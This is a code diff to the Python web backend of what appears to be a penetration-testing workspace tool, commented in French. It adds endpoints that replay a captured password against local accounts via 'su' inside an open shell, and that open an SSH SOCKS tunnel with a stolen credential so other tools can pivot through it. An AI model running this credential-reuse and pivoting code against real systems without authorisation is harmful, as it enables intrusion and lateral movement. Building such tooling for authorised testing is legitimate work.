@@ -379,6 +379,14 @@ class QuestToggle(BaseModel):
     done: bool = True
 
 
+class CredTestBody(BaseModel):
+    job_id: str = ""
+
+
+class QuickTunnelBody(BaseModel):
+    cred_id: str
+
+
 class RevShell(BaseModel):
     lhost: str = ""                       # IP d'écoute (vide = détection auto : tun0 en priorité)
     lport: int = 4444                     # port du listener
@@ -2456,6 +2464,115 @@ def create_app(token: str | None = None, *, host: str = "127.0.0.1", port: int =
             "findings": analyzed.get("findings", []), "summary": analyzed.get("summary", "")}))
         return quests_view(ws)
 
+    @app.post("/api/workspaces/{name}/quests/creds/{cred_id}/test", dependencies=[api])
+    async def quest_test_cred(name: str, cred_id: str, body: CredTestBody):
+        """Rejoue un mot de passe trouvé sur les comptes locaux (su), dans le shell actif."""
+        ws = ws_or_404(name)
+        st = ws.load()
+        cred = next((c for c in st.creds if c.id == cred_id), None)
+        if cred is None or cred.kind != "mot de passe" or not cred.secret:
+            raise HTTPException(404, "Identifiant introuvable ou pas un mot de passe")
+        sess = shells_mod.active_session(ws, jobs.list_jobs(ws))
+        job_id = body.job_id or (sess["id"] if sess else "")
+        if not job_id:
+            raise HTTPException(409, "Aucun shell actif : ouvre d'abord un shell")
+        users = postexploit.section((st.privesc or {}).get("raw", ""), "USERS")
+        candidates = list(dict.fromkeys(
+            [u.split(":", 1)[0] for u in users if u.split(":", 1)[0]] + ([cred.user] if cred.user else [])))
+        candidates = [u for u in candidates if re.fullmatch(r"[\w.-]{1,32}", u)][:12] or [cred.user or "root"]
+        cmd = "; ".join(
+            f"echo {shlex.quote(cred.secret)} | su {shlex.quote(u)} -c id 2>&1 | grep -q '^uid=' "
+            f"&& echo OK:{u} || echo NO:{u}" for u in candidates)
+        try:
+            res = await jobs.exec_shell(job_id, cmd, timeout=25)
+        except KeyError as e:
+            raise HTTPException(409, str(e))
+        except ValueError as e:
+            raise HTTPException(400, str(e))
+        ok = sorted({ln.split(":", 1)[1] for ln in res.get("stdout", "").splitlines() if ln.startswith("OK:")})
+        out: dict = {}
+
+        def apply(stt):
+            found = []
+            for u in ok:
+                if u == cred.user:
+                    ref = next((c for c in stt.creds if c.id == cred_id), None)
+                    if ref and not ref.valid:
+                        ref.valid = True
+                        ref.service = ref.service or "su (local)"
+                        journal_mod.add_entry(stt, "cred", f"Identifiant valide : {u} (su, local)", phase="access")
+                    found.append(u)
+                    continue
+                dup = next((c for c in stt.creds if c.user == u and c.secret == cred.secret), None)
+                if dup is None:
+                    stt.creds.append(Cred(id=uuid.uuid4().hex[:8], user=u, secret=cred.secret, kind="mot de passe",
+                                          service="su (local)", valid=True,
+                                          source=f"réutilisé (mot de passe de {cred.user or '?'})"))
+                    journal_mod.add_entry(stt, "cred", f"Identifiant valide : {u} (réutilisé, su)", phase="access")
+                elif not dup.valid:
+                    dup.valid = True
+                found.append(u)
+            out["found"] = found
+        ws.update(apply)
+        return {"tested": candidates, "ok": out.get("found", [])}
+
+    @app.post("/api/workspaces/{name}/quests/tunnel", dependencies=[api])
+    async def quest_tunnel(name: str, body: QuickTunnelBody):
+        """Monte un tunnel SSH -D avec un identifiant déjà valide, et route les autres outils dessus."""
+        ws = ws_or_404(name)
+        st = ws.load()
+        cred = next((c for c in st.creds if c.id == body.cred_id), None)
+        if cred is None or not cred.valid or cred.kind != "mot de passe" or not cred.user:
+            raise HTTPException(400, "Choisis un mot de passe déjà valide, avec un utilisateur")
+        existing = pivot_view(ws)
+        if existing["socks"] and existing["route_tools"]:
+            return {"ok": True, "already": True, **existing["socks"]}
+        tool = load_registry().get("ssh-socks")
+        if not tool.installed:
+            raise HTTPException(400, f"{tool.needs} n'est pas installé")
+        port = shells_mod.next_port([], preferred=1080)
+        try:
+            job = await launch(ws, tool, {"user": cred.user, "socks_port": str(port)})
+        except (KeyError, RuntimeError, ValueError, PermissionError) as e:
+            raise HTTPException(400, f"Tunnel non lancé : {e}")
+        q = jobs.subscribe()
+        sent, deadline = False, time.monotonic() + 10
+        try:
+            while time.monotonic() < deadline:
+                try:
+                    ev = await asyncio.wait_for(q.get(), timeout=deadline - time.monotonic())
+                except asyncio.TimeoutError:
+                    break
+                if ev.get("type") == "output" and ev.get("job") == job.id:
+                    if not sent and re.search(r"(?i)password", str(ev.get("data") or "")):
+                        await jobs.write(job.id, cred.secret + "\n")
+                        sent = True
+                elif (ev.get("type") == "job" and isinstance(ev.get("job"), dict)
+                      and ev["job"].get("id") == job.id and ev["job"].get("status") != "running"):
+                    break
+        finally:
+            jobs.unsubscribe(q)
+        if not sent:
+            await jobs.cancel(job.id)
+            raise HTTPException(400, "Pas d'invite de mot de passe reçue : regarde la console du job")
+        up = False
+        for _ in range(20):
+            await asyncio.sleep(0.5)
+            if pivot_mod.socks_alive(port):
+                up = True
+                break
+        if not up:
+            await jobs.cancel(job.id)
+            raise HTTPException(400, "Le tunnel ne répond pas : mot de passe refusé ou SSH injoignable")
+        def mark_service(stt):
+            ref = next((c for c in stt.creds if c.id == cred.id), None)
+            if ref and not ref.service:
+                ref.service = "ssh"
+        ws.update(mark_service)
+        pivot_mod.set_active(ws, jobs.list_jobs(ws), job.id)
+        pivot_mod.set_route_tools(ws, jobs.list_jobs(ws), True)
+        return {"ok": True, "job": job.id, "host": "127.0.0.1", "port": port}
+
     @app.post("/api/workspaces/{name}/quests/{quest_id}", dependencies=[api])
     def set_quest(name: str, quest_id: str, body: QuestToggle):
         ws = ws_or_404(name)
@@ -2473,6 +2590,7 @@ def create_app(token: str | None = None, *, host: str = "127.0.0.1", port: int =
         except ValueError as e:
             raise HTTPException(400, str(e))
         return quests_view(ws)
+
 
     # ── Décodeur / Encodeur rapide (mini-CyberChef) ───────────────────────────
     @app.post("/api/codec", dependencies=[api])
